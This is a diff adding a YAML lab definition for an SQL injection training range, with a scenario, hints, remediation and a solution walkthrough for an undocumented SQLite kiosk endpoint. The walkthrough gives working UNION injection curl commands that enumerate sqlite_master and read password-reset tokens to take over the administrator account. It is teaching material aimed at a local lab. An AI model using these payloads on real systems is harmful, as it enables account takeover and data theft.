@@ -1,0 +1,109 @@
+# REST-06 — The kiosk endpoint missing from the docs
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: REST-06
+order: 29
+title: The kiosk endpoint missing from the docs
+category: rest-api
+technique: engine
+api: rest
+difficulty: Intermediate
+engine: sqlite
+optional: false
+cwe:
+- CWE-89
+summary: An endpoint left out of the OpenAPI document, on an embedded SQLite database.
+scenario: >-
+  The in-store kiosks look products up by scanned barcode. Their endpoint was taken out of the public OpenAPI
+  document when partners started using the API, but it still answers, and nobody reviewed it again. This lab
+  instance runs on an embedded SQLite database.
+objective: >-
+  Sign in to the shop as <code>administrator</code>. There is a pending password reset for that account; its token is
+  in a table you will have to find. Use it at <code>/account/reset-password?token=…</code>, choose a new password and
+  sign in.
+application:
+  feature: api.kiosk.barcode
+  feature_name: Mobile API kiosk barcode lookup (undocumented)
+  route: GET /api/v2/kiosk/products
+  parameter: barcode (query string)
+  query_context: String literal in WHERE p.sku = '…'; 4 columns; SQLite
+  verbose_errors: false
+  entry_point: /api/v2/kiosk/products
+completion:
+  validator: admin_session
+  condition: An authenticated session exists in this lab instance for the administrator account.
+  evidence: The shop's sign-in handler records which account a new session belongs to; a session for administrator
+    in this lab instance completes the lab.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened.
+- SQL-01 helps.
+learning_objectives:
+- Find endpoints that are not in an API's description by reading what is published next to it.
+- Fingerprint SQLite and enumerate it through <code>sqlite_master</code>.
+accounts:
+- username: administrator
+  password: unknown — random per reset
+  role: Target account
+  you: false
+hints:
+- <code>/api/docs/</code> lists more than the two OpenAPI documents.
+- The changelog names an endpoint that the OpenAPI document no longer lists. Try a SKU such as <code>AUD-10013</code> on it.
+- There is no information_schema here. <code>sqlite_version()</code> tells you the engine; <code>sqlite_master</code> lists the tables.
+solution:
+  walkthrough:
+  - text: >-
+      Launch the lab and copy the shop tab's <code>nexamart_session</code> cookie. Every request below sends it:
+      without it the API answers from the live store, not your lab.
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'The docs folder has a changelog next to the OpenAPI documents. Version 2.4.0 moved the kiosk lookup out of the public document:'
+    code: |-
+      curl -s "$SHOP/api/docs/"
+      curl -s "$SHOP/api/docs/CHANGELOG.md"
+  - text: 'The endpoint still answers. Four columns come back:'
+    code: curl -s -b "$C" "$SHOP/api/v2/kiosk/products?barcode=AUD-10013"
+  - text: 'Find out which database this is, then list its tables:'
+    code: |-
+      curl -s -b "$C" -G "$SHOP/api/v2/kiosk/products" --data-urlencode "barcode=x' UNION SELECT sqlite_version(),NULL,NULL,NULL--"
+      curl -s -b "$C" -G "$SHOP/api/v2/kiosk/products" --data-urlencode "barcode=x' UNION SELECT name,sql,NULL,NULL FROM sqlite_master WHERE type='table'--"
+  - text: '<code>password_resets</code> has <code>user_id</code>, <code>token</code> and <code>used_at</code>. Read the pending tokens with their usernames:'
+    code: curl -s -b "$C" -G "$SHOP/api/v2/kiosk/products" --data-urlencode "barcode=x' UNION SELECT u.username,r.token,NULL,NULL FROM password_resets r JOIN users u ON u.id=r.user_id WHERE r.used_at IS NULL--"
+  - text: >-
+      Open <code>/account/reset-password?token=…</code> in the launched tab with the administrator's token, choose a
+      new password and sign in as <code>administrator</code>. Solved.
+source_to_sink:
+- 'Source: barcode (query string) — sent to GET /api/v2/kiosk/products.'
+- 'Feature: Mobile API kiosk barcode lookup (undocumented).'
+- >-
+  While this lab runs in vulnerable mode the API dispatches to kiosk_products() in vulnerable/api_rest.py; otherwise
+  the parameterised kiosk_products() runs.
+- >-
+  Sink: the value is concatenated into the SQL text (String literal in WHERE p.sku = '…'; 4 columns; SQLite) and
+  executed by Database.raw() on SQLite 3, as this lab's own least-privilege account.
+- 'Observed: An authenticated session exists in this lab instance for the administrator account.'
+root_cause: >-
+  The kiosk handler builds its SQL statement by inserting barcode directly into the query text. Leaving the
+  endpoint out of the OpenAPI document did not remove it: undocumented endpoints are still reachable and tend to
+  miss the reviews the documented ones get.
+remediation: >-
+  Keep the SQL text fixed and pass every value as a driver parameter, as kiosk_products() in repositories/api.py
+  does. Keep an inventory of every route the API serves (not only the documented ones), and put internal
+  endpoints behind their own authentication or network boundary. Defence in depth: a least-privilege database
+  account per application, statement timeouts and generic error answers.
+engine_notes: >-
+  SQLite has no information_schema; <code>sqlite_master</code> (<code>type, name, tbl_name, sql</code>) holds every
+  table with its CREATE statement. The version is <code>sqlite_version()</code>, strings are joined with
+  <code>||</code>, and the Python driver refuses stacked statements.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the SQLite 3 template,
+    creates a new least-privilege account and writes newly randomised secrets. The instance's generation number
+    goes up, so any shop session still bound to the old instance is signed out. Your progress record (solved before,
+    hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-REST-06
+  vulnerable: nexamart.storefront.vulnerable.api_rest.kiosk_products
+  secure: nexamart.storefront.repositories.api.kiosk_products
+regression_test: tests/test_labs.py::x_rest06
